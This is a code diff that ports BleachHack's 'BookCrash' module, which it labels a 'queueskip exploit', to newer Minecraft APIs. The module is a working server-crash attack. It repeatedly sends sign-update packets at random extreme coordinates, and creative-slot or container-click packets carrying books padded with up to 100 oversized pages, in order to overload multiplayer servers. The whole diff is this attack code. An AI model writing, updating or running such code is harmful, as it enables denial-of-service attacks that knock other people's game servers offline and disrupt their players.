@@ -21,19 +21,23 @@ import org.bleachhack.setting.module.SettingMode;
 import org.bleachhack.setting.module.SettingSlider;
 import org.bleachhack.setting.module.SettingToggle;
 
+import java.util.ArrayList;
+import java.util.List;
 import it.unimi.dsi.fastutil.ints.Int2ObjectMap;
 import it.unimi.dsi.fastutil.ints.Int2ObjectOpenHashMap;
-import net.minecraft.item.ItemStack;
-import net.minecraft.item.Items;
-import net.minecraft.nbt.NbtCompound;
-import net.minecraft.nbt.NbtList;
-import net.minecraft.nbt.NbtString;
-import net.minecraft.network.packet.c2s.play.ClickSlotC2SPacket;
-import net.minecraft.network.packet.c2s.play.CreativeInventoryActionC2SPacket;
-import net.minecraft.network.packet.c2s.play.UpdateSignC2SPacket;
-import net.minecraft.network.packet.s2c.common.DisconnectS2CPacket;
-import net.minecraft.screen.slot.SlotActionType;
-import net.minecraft.util.math.BlockPos;
+import net.minecraft.core.component.DataComponents;
+import net.minecraft.network.HashedStack;
+import net.minecraft.world.item.ItemStack;
+import net.minecraft.server.network.Filterable;
+import net.minecraft.world.item.component.WritableBookContent;
+import net.minecraft.world.level.block.entity.SignTextSlot;
+import net.minecraft.world.item.Items;
+import net.minecraft.network.protocol.game.ServerboundContainerClickPacket;
+import net.minecraft.network.protocol.game.ServerboundSetCreativeModeSlotPacket;
+import net.minecraft.network.protocol.game.ServerboundSignUpdatePacket;
+import net.minecraft.network.protocol.common.ClientboundDisconnectPacket;
+import net.minecraft.world.inventory.ContainerInput;
+import net.minecraft.core.BlockPos;
 
 /* Rebranded queueskip exploit. credit > https://www.youtube.com/watch?v=-BA4ABlFJuc */
 public class BookCrash extends Module {
@@ -57,10 +61,6 @@ public class BookCrash extends Module {
 			return;
 
 		ItemStack bookObj = new ItemStack(Items.WRITABLE_BOOK);
-		NbtList list = new NbtList();
-		NbtCompound tag = new NbtCompound();
-		String author = "Bleach";
-		String title = "\n Bleachhack Owns All \n";
 
 		String size = "";
 		int pages = Math.min(getSetting(4).asSlider().getValueInt(), 100);
@@ -82,30 +82,27 @@ public class BookCrash extends Module {
 			String text = "bh ontop";
 			Random rand = new Random();
 			for (int i = 0; i < getSetting(1).asSlider().getValue(); i++) {
-				mc.player.networkHandler.sendPacket(new UpdateSignC2SPacket(
-						new BlockPos(rand.nextInt(29999999), rand.nextInt(29999999), rand.nextInt(29999999)),true, text, text, text, text));
+				mc.player.connection.send(new ServerboundSignUpdatePacket(
+						new BlockPos(rand.nextInt(29999999), rand.nextInt(29999999), rand.nextInt(29999999)),
+						List.of(text, text, text, text), SignTextSlot.FRONT));
 			}
 		} else {
-			for (int i = 0; i < pages; i++) {
-				NbtString tString = NbtString.of(size);
-				list.add(tString);
-			}
+			// 26.3: book pages are an item component, no longer loose NBT.
+			List<Filterable<String>> bookPages = new ArrayList<>();
+			for (int i = 0; i < pages; i++)
+				bookPages.add(Filterable.passThrough(size));
 
-			tag.putString("author", author);
-			tag.putString("title", title);
-			tag.put("pages", list);
-
-			bookObj.setSubNbt("pages", list);
-			bookObj.setNbt(tag);
+			bookObj.set(DataComponents.WRITABLE_BOOK_CONTENT, new WritableBookContent(bookPages));
 
 			for (int i = 0; i < getSetting(1).asSlider().getValue(); i++) {
 				if (getSetting(0).asMode().getMode() == 0) {
-					Int2ObjectMap<ItemStack> map = new Int2ObjectOpenHashMap<>(1);
-					map.put(0, bookObj);
+					Int2ObjectMap<HashedStack> map = new Int2ObjectOpenHashMap<>(1);
+					map.put(0, HashedStack.create(bookObj, mc.player.connection.decoratedHashOpsGenenerator()));
 
-					mc.player.networkHandler.sendPacket(new ClickSlotC2SPacket(0, 0, 0, 0, SlotActionType.PICKUP, bookObj, map));
+					mc.player.connection.send(new ServerboundContainerClickPacket(0, 0, (short) 0, (byte) 0, ContainerInput.PICKUP, map,
+							HashedStack.create(bookObj, mc.player.connection.decoratedHashOpsGenenerator())));
 				} else {
-					mc.player.networkHandler.sendPacket(new CreativeInventoryActionC2SPacket(0, bookObj));
+					mc.player.connection.send(new ServerboundSetCreativeModeSlotPacket(0, bookObj));
 				}
 			}
 		}
@@ -113,7 +110,7 @@ public class BookCrash extends Module {
 
 	@BleachSubscribe
 	public void EventDisconnect(EventPacket.Read event) {
-		if (event.getPacket() instanceof DisconnectS2CPacket && getSetting(5).asToggle().getState())
+		if (event.getPacket() instanceof ClientboundDisconnectPacket && getSetting(5).asToggle().getState())
 			setEnabled(false);
 	}
 
